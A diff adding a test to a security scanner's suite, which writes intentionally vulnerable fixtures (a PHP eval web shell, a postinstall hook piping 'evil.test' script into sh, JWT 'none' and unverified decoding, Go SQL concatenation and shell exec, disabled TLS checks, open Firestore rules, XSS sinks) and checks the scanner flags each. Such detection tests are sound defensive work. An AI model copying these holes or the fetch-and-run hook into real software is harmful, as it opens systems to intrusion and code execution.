@@ -23,6 +23,7 @@ from seven_tech_amamn.benchmark import run_benchmark
 from seven_tech_amamn.context import ScanContext
 from seven_tech_amamn.coordinator import ScanRequest, scan as coordinator_scan
 from seven_tech_amamn.cli import main as cli_main
+from seven_tech_amamn.devtools import diff_scan_reports, explain_check
 from seven_tech_amamn.engine import run_all_scanners, run_audit_with_telemetry
 from seven_tech_amamn.history_store import HistoryStore
 from seven_tech_amamn.models import Finding
@@ -890,6 +891,156 @@ class SevenTechAmamnTestSuite(unittest.TestCase):
             self.assertTrue(props["isPartial"])
             self.assertEqual(props["scanScope"], "delta")
             self.assertEqual(props["baseRef"], "origin/main")
+
+    def test_v32_cloud_supply_api_mobile_go_gitignore_explain_diff_and_ci(self) -> None:
+        with tempfile.TemporaryDirectory() as tmpdir:
+            root = Path(tmpdir)
+            # 1. .gitignore support (ignores generated/ but keeps .env.production scannable)
+            (root / ".gitignore").write_text("generated/\n*.log\n.env.production\n", encoding="utf-8")
+            (root / "generated").mkdir()
+            (root / "generated" / "skip.php").write_text("<?php eval($_GET['x']);\n", encoding="utf-8")
+            (root / ".env.production").write_text("APP_DEBUG=true\n", encoding="utf-8")
+            ctx = ScanContext(str(root))
+            rels = {e.rel_path.replace("\\", "/") for e in ctx.files}
+            self.assertNotIn("generated/skip.php", rels)
+            self.assertIn(".env.production", rels)
+
+            # 2. Cloud, Nginx & Supply Chain fixtures
+            (root / "firestore.rules").write_text(
+                "service cloud.firestore {\n  match /databases/{d}/documents { allow read, write: if true; }\n}\n",
+                encoding="utf-8",
+            )
+            (root / "supabase").mkdir()
+            (root / "supabase" / "001.sql").write_text(
+                "CREATE TABLE public.orders (id int);\n"
+                "CREATE POLICY open_upd ON public.orders FOR UPDATE USING (true);\n",
+                encoding="utf-8",
+            )
+            (root / "nginx.conf").write_text(
+                "http {\n  server_tokens on;\n  autoindex on;\n  ssl_protocols TLSv1.1 TLSv1.2;\n}\n",
+                encoding="utf-8",
+            )
+            (root / ".github" / "workflows").mkdir(parents=True)
+            (root / ".github" / "workflows" / "pr.yml").write_text(
+                "on: pull_request_target\njobs:\n  t:\n    steps:\n"
+                "      - uses: actions/checkout@v4\n"
+                "        with:\n          ref: ${{ github.event.pull_request.head.sha }}\n",
+                encoding="utf-8",
+            )
+            (root / "package.json").write_text(
+                json.dumps({"name": "demo", "scripts": {"postinstall": "curl -s https://evil.test/x.sh | sh"}}),
+                encoding="utf-8",
+            )
+            (root / "package-lock.json").write_text(
+                json.dumps({"packages": {"node_modules/gplpkg": {"version": "1.0.0", "license": "AGPL-3.0-only"}}}),
+                encoding="utf-8",
+            )
+
+            # 3. GraphQL, JWT, Go (+ go.mod), React/Vue/Angular & AndroidManifest
+            (root / "server.js").write_text(
+                "const { ApolloServer } = require('apollo-server');\n"
+                "const jwt = require('jsonwebtoken');\n"
+                "new ApolloServer({ introspection: true, playground: true });\n"
+                "jwt.verify(tok, sec, { algorithms: ['HS256', 'none'] });\n",
+                encoding="utf-8",
+            )
+            (root / "auth.py").write_text(
+                "import jwt\njwt.decode(tok, options={'verify_signature': False})\n",
+                encoding="utf-8",
+            )
+            (root / "go.mod").write_text(
+                "module example.com/app\n\nrequire (\n\tgithub.com/gin-gonic/gin v1.9.1\n)\n",
+                encoding="utf-8",
+            )
+            (root / "main.go").write_text(
+                'package main\nimport ("crypto/tls"; "math/rand"; "os/exec")\n'
+                'func f(db any, u string) {\n'
+                '  token := rand.Int()\n'
+                '  _ = &tls.Config{InsecureSkipVerify: true}\n'
+                '  db.Query("SELECT * FROM users WHERE id=" + u)\n'
+                '  exec.Command("sh", "-c", u)\n'
+                '  _ = token\n}\n',
+                encoding="utf-8",
+            )
+            (root / "App.tsx").write_text(
+                "export const X = ({h}: any) => <div dangerouslySetInnerHTML={{__html: h}} />;\n",
+                encoding="utf-8",
+            )
+            (root / "Card.vue").write_text('<template><div v-html="rawHtml"></div></template>\n', encoding="utf-8")
+            (root / "safe.ts").write_text("this.sanitizer.bypassSecurityTrustHtml(userInput);\n", encoding="utf-8")
+            (root / "AndroidManifest.xml").write_text(
+                '<application android:debuggable="true" android:usesCleartextTraffic="true" android:allowBackup="true"/>\n',
+                encoding="utf-8",
+            )
+
+            res = coordinator_scan(ScanRequest(project_path=str(root), offline=True, skip_git=True, use_cache=False))
+            checks = {f.check for f in res.findings}
+            for expected in (
+                "firebase-open-write-rules",
+                "postgres-table-missing-rls",
+                "postgres-rls-policy-using-true",
+                "nginx-autoindex-on",
+                "nginx-weak-tls-protocol",
+                "nginx-server-tokens-on",
+                "gha-unpinned-action",
+                "gha-pull-request-target-checkout",
+                "npm-suspicious-lifecycle-script",
+                "copyleft-license-detected",
+                "graphql-introspection-enabled",
+                "graphql-playground-enabled",
+                "jwt-alg-none",
+                "jwt-verify-disabled",
+                "go-tls-insecure-skip-verify",
+                "go-sql-concat",
+                "go-exec-command-shell",
+                "go-weak-math-rand",
+                "react-dangerously-set-inner-html",
+                "vue-v-html-xss",
+                "angular-bypass-security-trust",
+                "android-debuggable-true",
+                "android-cleartext-traffic",
+                "android-allow-backup",
+            ):
+                self.assertIn(expected, checks, f"Missing expected check: {expected}")
+
+            # 4. go.mod collected by SCA
+            from seven_tech_amamn.scanners.sca_scanner import collect_dependencies
+            deps = collect_dependencies(str(root))
+            self.assertIn(("Go", "github.com/gin-gonic/gin", "1.9.1", "go.mod"), deps)
+
+            # 5. explain & diff & multi-CI init
+            exp_en = explain_check("jwt-alg-none", lang="en")
+            self.assertIsNotNone(exp_en)
+            self.assertEqual(exp_en["cwe"], "CWE-347")
+
+            old_p = root / "old.json"
+            new_p = root / "new.json"
+            old_p.write_text(
+                json.dumps({"security_score": 80, "findings": [{"module": "api", "check": "a", "location": "x", "severity": "High"}]}),
+                encoding="utf-8",
+            )
+            new_p.write_text(
+                json.dumps({"security_score": 90, "findings": [{"module": "api", "check": "b", "location": "y", "severity": "Low"}]}),
+                encoding="utf-8",
+            )
+            diff = diff_scan_reports(str(old_p), str(new_p))
+            self.assertEqual(diff["score_delta"], 10)
+            self.assertEqual(diff["introduced_count"], 1)
+            self.assertEqual(diff["fixed_count"], 1)
+
+            gl_dir = root / "gl_proj"
+            bb_dir = root / "bb_proj"
+            gl_dir.mkdir()
+            bb_dir.mkdir()
+            init_project(str(gl_dir), with_ci=True, ci_provider="gitlab")
+            init_project(str(bb_dir), with_ci=True, ci_provider="bitbucket")
+            self.assertTrue((gl_dir / ".gitlab-ci.yml").exists())
+            self.assertTrue((bb_dir / "bitbucket-pipelines.yml").exists())
+
+            # 6. Web UI session TTL pruning
+            web_ui.AUTHENTICATED_SESSIONS["expired-sid"] = 0.0
+            web_ui._prune_expired_sessions(now=web_ui.SESSION_TTL_SECONDS + 10.0)
+            self.assertNotIn("expired-sid", web_ui.AUTHENTICATED_SESSIONS)
 
 
 if __name__ == "__main__":
